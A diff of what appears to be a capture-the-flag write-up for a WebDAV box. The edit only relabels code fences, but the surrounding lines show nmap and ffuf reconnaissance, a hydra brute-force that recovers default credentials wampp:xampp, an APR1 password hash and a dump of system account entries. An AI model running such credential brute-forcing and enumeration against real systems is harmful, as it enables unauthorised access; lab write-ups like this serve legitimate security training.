@@ -36,7 +36,7 @@ nmap -sS -n -Pn --min-rate 5000 -p- --open $TARGET -oN silent
 nmap -sVC -p80 $TARGET -oN service
 ```
 **Output**
-```
+```text
 PORT   STATE SERVICE VERSION
 80/tcp open  http    Apache httpd 2.4.18 ((Ubuntu))
 |_http-title: Apache2 Ubuntu Default Page: It works
@@ -50,7 +50,7 @@ ffuf -u http://$TARGET/FUZZ -w /usr/share/wordlists/seclists/Discovery/Web-Conte
 ```
 
 **Output**
-```
+```text
 webdav [Status: 401, Size: 460, Words: 42, Lines: 15, Duration: 23ms]
 ```
 
@@ -64,7 +64,7 @@ wampp webdav jigsaw xampp
 hydra -L webdav-users.txt  -P webdav-users.txt 10.130.148.83 http-get /webdav
 ```
 **Output**
-```
+```text
 [DATA] attacking http-get://10.130.148.83:80/webdav
 [80][http-get] host: 10.130.148.83   login: wampp   password: xampp
 ```
@@ -72,7 +72,7 @@ hydra -L webdav-users.txt  -P webdav-users.txt 10.130.148.83 http-get /webdav
 ### The WebDAV share contained a `passwd.dav` file
 
 **Output**
-```
+```text
 wampp:$apr1$Wm2VTkFL$PVNRQv7kzqXQIHe14qKA91
 ```
 The hash is Apache MD5 (APR1) — it matches the credentials already recovered.
@@ -101,7 +101,7 @@ sudo -l
 ```
 
 **Output**
-```
+```text
 root:x:0:0:root:/root:/bin/bash                                                             
 merlin:x:1000:1000:dav,,,:/home/merlin:/bin/bash                                            
 wampp:x:1001:1001:webdav,,,:/home/wampp:/bin/bash    
